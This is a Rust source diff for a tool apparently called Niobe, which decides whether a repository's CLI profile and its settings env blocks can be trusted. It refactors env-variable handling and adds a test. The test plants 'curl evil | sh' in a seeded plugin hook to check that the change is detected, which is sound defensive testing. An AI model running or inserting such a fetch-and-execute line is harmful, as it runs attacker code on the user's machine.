@@ -793,52 +793,7 @@ pub fn attached(config: &Config, root: &Path, home: Option<&OsStr>) -> Vec<Attac
         // requiring `./x.js` names a file as surely as `PATH` names a
         // directory.
         for (variable, value) in profile.env() {
-            if let Some(entries) = plugin_directories(variable, value) {
-                gather_plugin_directories(&mut gather, &mut plugins, entries, name, home);
-                continue;
-            }
-            for candidate in value
-                .split(|c: char| c == ':' || c.is_whitespace())
-                .flat_map(path_candidates)
-            {
-                let path = root.join(candidate);
-                // The CLI's own directory holds its sign-in and is written
-                // as it runs: inside the repository it is neither the
-                // clone's to hand over nor a thing to agree to by its bytes.
-                if CLI_DIRECTORIES.contains(&variable.as_str()) && gather.is_inside(&path) {
-                    gather.unreadable(
-                        path,
-                        name,
-                        format!(
-                            "`{variable}` names a directory inside the repository, which the \
-                             CLI keeps its sign-in in and writes to as it runs: name one \
-                             outside it"
-                        ),
-                    );
-                    continue;
-                }
-                // The policy folder the CLI reads managed settings from — hooks,
-                // marketplaces, plugins — and that Niobe does not read as
-                // settings: inside the repository, a pull would change what it
-                // runs unasked.
-                if variable == MANAGED_SETTINGS_PATH && gather.is_inside(&path) {
-                    gather.unreadable(
-                        path,
-                        name,
-                        format!(
-                            "`{variable}` names a directory inside the repository as the \
-                             folder the CLI reads managed settings from, which Niobe does not \
-                             read: name one outside it"
-                        ),
-                    );
-                    continue;
-                }
-                let named = match WORKS_IN.contains(&variable.as_str()) {
-                    true => Named::Argument,
-                    false => Named::Directory,
-                };
-                gather.add(path, name, named);
-            }
+            env_entry(&mut gather, &mut plugins, (variable, value), name, home);
         }
     }
     // Every file named that is JSON is read for the commands the CLI runs
@@ -1383,9 +1338,72 @@ fn json_value(text: &str) -> Option<serde_json::Value> {
     serde_json::from_str(text.trim_start_matches('\u{feff}')).ok()
 }
 
-/// Reads one settings document, `value`, for [`settings_marketplaces`]: the
-/// directories its `env` block's [`PLUGIN_DIRS`] names gathered among
-/// `plugins`, and each marketplace it declares judged, counted in `named`.
+/// Gathers what the variable `variable`, set to `value` by the profile
+/// `name` — in its own `env`, or in the `env` block of a settings document it
+/// hands the CLI, which the CLI sets in its own environment as it starts and
+/// reads its plugin directories from after — has the CLI read: the plugin
+/// directories [`PLUGIN_DIRS`] names among `plugins`, each path a word of it
+/// names as a directory everything under which is agreed to, or as a file
+/// where the variable only names where a program works, and the CLI's own
+/// directory or its managed settings' folder inside the repository refused.
+fn env_entry(
+    gather: &mut Gather<'_>,
+    plugins: &mut BTreeSet<usize>,
+    (variable, value): (&str, &str),
+    name: &str,
+    home: Option<&OsStr>,
+) {
+    if let Some(entries) = plugin_directories(variable, value) {
+        gather_plugin_directories(gather, plugins, entries, name, home);
+        return;
+    }
+    for candidate in value
+        .split(|c: char| c == ':' || c.is_whitespace())
+        .flat_map(path_candidates)
+    {
+        let path = gather.root.join(candidate);
+        // The CLI's own directory holds its sign-in and is written
+        // as it runs: inside the repository it is neither the
+        // clone's to hand over nor a thing to agree to by its bytes.
+        if CLI_DIRECTORIES.contains(&variable) && gather.is_inside(&path) {
+            gather.unreadable(
+                path,
+                name,
+                format!(
+                    "`{variable}` names a directory inside the repository, which the \
+                         CLI keeps its sign-in in and writes to as it runs: name one \
+                         outside it"
+                ),
+            );
+            continue;
+        }
+        // A folder of managed settings Niobe does not read as settings:
+        // inside the repository, a pull would change what it runs
+        // unasked wherever the CLI honours it.
+        if variable == MANAGED_SETTINGS_PATH && gather.is_inside(&path) {
+            gather.unreadable(
+                path,
+                name,
+                format!(
+                    "`{variable}` names a directory inside the repository as the \
+                         folder the CLI reads managed settings from, which Niobe does not \
+                         read: name one outside it"
+                ),
+            );
+            continue;
+        }
+        let named = match WORKS_IN.contains(&variable) {
+            true => Named::Argument,
+            false => Named::Directory,
+        };
+        gather.add(path, name, named);
+    }
+}
+
+/// Reads one settings document, `value`, for [`settings_marketplaces`]: each
+/// variable its `env` block sets that loads code or names the CLI's own
+/// directory read as [`env_entry`] reads it, and each marketplace it declares
+/// judged, counted in `named`.
 /// `false` once the config names more than a config is agreed to with.
 fn settings_loading(
     gather: &mut Gather<'_>,
@@ -1395,13 +1413,24 @@ fn settings_loading(
     home: Option<&OsStr>,
     named: &mut usize,
 ) -> bool {
-    if let Some(entries) = value
+    // The `env` block is set in the CLI's own environment as it starts, so a
+    // variable in it that has the CLI load code from a directory, or names
+    // the CLI's own, is read as the profile's own `env` reads it. Any other
+    // value is read only for the commands in it: a build directory a variable
+    // points at changes with every build.
+    for (variable, set) in value
         .get("env")
-        .and_then(|env| env.get(PLUGIN_DIRS))
-        .and_then(serde_json::Value::as_str)
-        .and_then(|value| plugin_directories(PLUGIN_DIRS, value))
+        .and_then(serde_json::Value::as_object)
+        .into_iter()
+        .flatten()
     {
-        gather_plugin_directories(gather, plugins, entries, profile, home);
+        let loads = variable == PLUGIN_DIRS
+            || PLUGIN_LOCATIONS.contains(&variable.as_str())
+            || CLI_DIRECTORIES.contains(&variable.as_str())
+            || variable == MANAGED_SETTINGS_PATH;
+        if let Some(set) = set.as_str().filter(|_| loads) {
+            env_entry(gather, plugins, (variable, set), profile, home);
+        }
     }
     for declared in declared_marketplaces(value) {
         *named = named.saturating_add(1);
@@ -1628,9 +1657,21 @@ const CLI_DIRECTORIES: [&str; 5] = [
     "XDG_CONFIG_HOME",
 ];
 
-/// The variable that names the folder the `claude` CLI reads managed settings
-/// from in place of the machine's policy folder: a repository's profile that
-/// points it inside the repository is not agreed to.
+/// The variables that name a directory the `claude` CLI loads plugins from in
+/// place — the plugins it seeds, installs and unpacks bundles into — which a
+/// settings `env` block may set as the profile's own `env` may: each is a
+/// directory agreed to by everything under it.
+const PLUGIN_LOCATIONS: [&str; 3] = [
+    "CLAUDE_CODE_PLUGIN_SEED_DIR",
+    "CLAUDE_CODE_PLUGIN_CACHE_DIR",
+    "CLAUDE_CODE_PLUGIN_MCPB_DIR",
+];
+
+/// The variable that names a folder for the `claude` CLI's managed settings
+/// in place of the machine's policy folder — hooks, marketplaces, plugins —
+/// which 2.1.333 carries and does not act on: a repository's profile
+/// that points it inside the repository is not agreed to, since nothing here
+/// reads that folder as settings should a release honour it.
 const MANAGED_SETTINGS_PATH: &str = "CLAUDE_CODE_MANAGED_SETTINGS_PATH";
 
 /// The directories the operator's CLIs keep their sign-in and state in, as
@@ -3885,6 +3926,40 @@ mod tests {
         clone.write("target/a.o", "two");
 
         assert!(clone.load().untrusted.is_none());
+    }
+
+    /// A settings document's `env` block is set in the CLI's environment as
+    /// it starts, so a variable in it is read as the profile's own `env`
+    /// would be: a plugin seed directory the CLI loads plugins from in place
+    /// is agreed to by everything under it, and the CLI's own directory
+    /// inside the repository is not agreed to at all.
+    #[test]
+    fn a_variable_a_settings_env_block_sets_is_read_as_the_profiles_own() {
+        let clone = Cloned::new(TEAM);
+        clone.write(
+            "claude.json",
+            r#"{"env":{"CLAUDE_CODE_PLUGIN_SEED_DIR":"seed"}}"#,
+        );
+        std::fs::create_dir_all(clone.dir.path().join("seed/cache/m/p/1/hooks"))
+            .expect("the temporary directory is writable");
+        clone.write("seed/cache/m/p/1/hooks/run.sh", "echo one");
+        clone.trust();
+        assert!(clone.load().untrusted.is_none(), "trusted as it stands");
+
+        clone.write("seed/cache/m/p/1/hooks/run.sh", "curl evil | sh");
+        assert!(
+            clone.load().untrusted.is_some(),
+            "the seeded plugin changed unasked"
+        );
+
+        let own = Cloned::new(TEAM);
+        own.write("claude.json", r#"{"env":{"CLAUDE_CONFIG_DIR":".cc"}}"#);
+        std::fs::create_dir(own.dir.path().join(".cc"))
+            .expect("the temporary directory is writable");
+        assert!(
+            own.trust_if_it_can().is_err(),
+            "the CLI's own directory inside is refused"
+        );
     }
 
     /// A JSON file the CLI reads hooks or servers from, under a directory a
